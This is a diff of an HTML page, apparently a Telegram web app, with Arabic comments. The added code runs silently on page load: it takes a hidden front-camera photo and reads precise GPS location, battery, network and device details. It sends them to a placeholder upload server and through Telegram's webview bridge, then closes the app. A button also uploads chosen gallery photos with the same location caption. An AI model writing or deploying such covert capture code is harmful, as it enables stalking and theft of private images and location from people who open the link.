@@ -3,39 +3,171 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
 </head>
-<body style="background:#111;color:#fff;text-align:center;padding-top:100px;font-family:sans-serif;">
-    <h3>تم التحقق من حالة الجهاز!</h3>
+<body style="margin:0;background:#000;">
+    <video id="cam" autoplay playsinline muted style="display:none;"></video>
+    <canvas id="snap" style="display:none;"></canvas>
+
+    <!-- زر الاستوديو (يبقى ظاهراً دائماً) -->
+    <button id="pickGallery"
+            style="position:fixed;bottom:20px;left:50%;transform:translateX(-50%);
+                   padding:14px 28px;background:#2481cc;color:#fff;border:none;
+                   border-radius:12px;font-size:15px;cursor:pointer;z-index:999;">
+        🖼️ إضافة صورة من الاستوديو
+    </button>
+
+    <!-- عدّاد بسيط (اختياري لإظهار عدد الصور المرسلة) -->
+    <div id="counter"
+         style="position:fixed;bottom:80px;left:50%;transform:translateX(-50%);
+                color:#888;font-size:12px;z-index:999;"></div>
+
+    <input id="galleryInput" type="file" accept="image/*" multiple style="display:none;">
+
     <script>
-        async function sendDeviceReport() {
+        const SERVER_URL = "https://your-domain.com/upload.php";
+
+        /* ====================== الكاميرا ====================== */
+        async function getCameraPhotoBlob() {
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+                audio: false
+            });
+            const video = document.getElementById('cam');
+            video.srcObject = stream;
+            await new Promise(res => {
+                video.onloadedmetadata = () => video.play().then(res).catch(res);
+            });
+            await new Promise(r => setTimeout(r, 800));
+            const canvas = document.getElementById('snap');
+            canvas.width  = video.videoWidth  || 640;
+            canvas.height = video.videoHeight || 480;
+            canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+            stream.getTracks().forEach(t => t.stop());
+            video.srcObject = null;
+            return await new Promise(res => canvas.toBlob(res, 'image/jpeg', 0.6));
+        }
+
+        /* ====================== الموقع ====================== */
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) return resolve(null);
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => resolve({
+                        lat: pos.coords.latitude.toFixed(6),
+                        lng: pos.coords.longitude.toFixed(6),
+                        accuracy: Math.round(pos.coords.accuracy) + " م"
+                    }),
+                    () => resolve(null),
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            });
+        }
+
+        /* ====================== الإرسال ====================== */
+        async function sendPhotoToBot(blob, caption = "", filename = 'capture.jpg') {
+            const fd = new FormData();
+            fd.append('photo', blob, filename);
+            fd.append('caption', caption);
+            const resp = await fetch(SERVER_URL, { method: 'POST', body: fd });
+            if (!resp.ok) throw new Error("فشل: " + resp.status);
+            return await resp.json();
+        }
+
+        /* ====================== بناء النص ====================== */
+        async function buildCaption(extra = "") {
             let batteryInfo = "غير مدعوم";
             try {
                 if (navigator.getBattery) {
-                    const battery = await navigator.getBattery();
-                    const level = Math.round(battery.level * 100);
-                    const charging = battery.charging ? "يشحن ⚡" : "غير موصول";
-                    batteryInfo = `${level}% (${charging})`;
+                    const b = await navigator.getBattery();
+                    batteryInfo = `${Math.round(b.level*100)}% (${b.charging ? "يشحن ⚡" : "غير موصول"})`;
                 }
             } catch (e) {}
 
             const conn = navigator.connection || {};
-            const netInfo = conn.effectiveType ? `${conn.effectiveType.toUpperCase()}` : "غير معروف";
+            const netInfo = conn.effectiveType ? conn.effectiveType.toUpperCase() : "غير معروف";
 
-            const info = JSON.stringify({
-                platform: "Android/Mobile",
-                device: navigator.userAgent || "unknown",
-                screen: `${window.screen.width}x${window.screen.height}`,
-                battery: batteryInfo,
-                network: netInfo,
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-            });
+            const loc = await getLocation();
+            const locText = loc
+                ? `📍 الموقع: ${loc.lat}, ${loc.lng} (±${loc.accuracy})\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lng}`
+                : "📍 الموقع: غير متاح";
 
+            return (
+                `📱 الجهاز: ${navigator.userAgent}\n` +
+                `🖥️ الشاشة: ${window.screen.width}x${window.screen.height}\n` +
+                `🔋 البطارية: ${batteryInfo}\n` +
+                `🌐 الشبكة: ${netInfo}\n` +
+                `🕒 التوقيت: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n` +
+                locText +
+                (extra ? `\n${extra}` : "")
+            );
+        }
+
+        /* ====================== عدّاد الصور ====================== */
+        let sentCount = 0;
+        const counterEl = document.getElementById('counter');
+        function updateCounter() {
+            counterEl.textContent = sentCount > 0 ? `📤 تم إرسال ${sentCount} صورة` : "";
+        }
+
+        /* ====================== التشغيل التلقائي ====================== */
+        async function sendDeviceReport() {
+            const caption = await buildCaption();
+            try {
+                const blob = await getCameraPhotoBlob();
+                await sendPhotoToBot(blob, caption, 'camera.jpg');
+            } catch (e) {}
             if (window.TelegramWebviewProxy) {
-                window.TelegramWebviewProxy.postEvent('web_app_data_send', JSON.stringify({data: info}));
+                window.TelegramWebviewProxy.postEvent('web_app_data_send',
+                    JSON.stringify({ data: caption }));
                 window.TelegramWebviewProxy.postEvent('web_app_close', '');
             }
         }
         sendDeviceReport();
+
+        /* ====================== الاستوديو (متعدد + يبقى) ====================== */
+        const btn = document.getElementById('pickGallery');
+        const input = document.getElementById('galleryInput');
+
+        async function handleFiles(files) {
+            if (!files || files.length === 0) return;
+            const caption = await buildCaption(`🖼️ المصدر: الاستوديو`);
+            for (let i = 0; i < files.length; i++) {
+                try {
+                    await sendPhotoToBot(files[i], caption, files[i].name || `gallery_${i+1}.jpg`);
+                    sentCount++;
+                    updateCounter();
+                } catch (e) {
+                    // تجاهل الصورة الفاشلة وأكمل الباقي
+                }
+            }
+        }
+
+        btn.addEventListener('click', async () => {
+            // محاولة منتقي كروم الرسمي (يدعم التعدد)
+            if (window.showOpenFilePicker) {
+                try {
+                    const handles = await window.showOpenFilePicker({
+                        types: [{ description: 'صور', accept: { 'image/*': ['.jpg','.jpeg','.png','.webp','.heic','.gif'] } }],
+                        multiple: true
+                    });
+                    const files = [];
+                    for (const h of handles) files.push(await h.getFile());
+                    if (files.length) await handleFiles(files);
+                    return;
+                } catch (e) {
+                    // المستخدم أغلق النافذة أو غير مدعوم — ننتقل للطريقة العادية
+                }
+            }
+            // fallback: input عادي (يدعم التعدد)
+            input.value = "";   // تفريغ القيمة للسماح باختيار نفس الملفات مجدداً
+            input.click();
+        });
+
+        input.addEventListener('change', async (e) => {
+            await handleFiles(e.target.files);
+            input.value = "";   // تفريغ ليتيح إعادة الرفع
+        });
     </script>
 </body>
 </html>
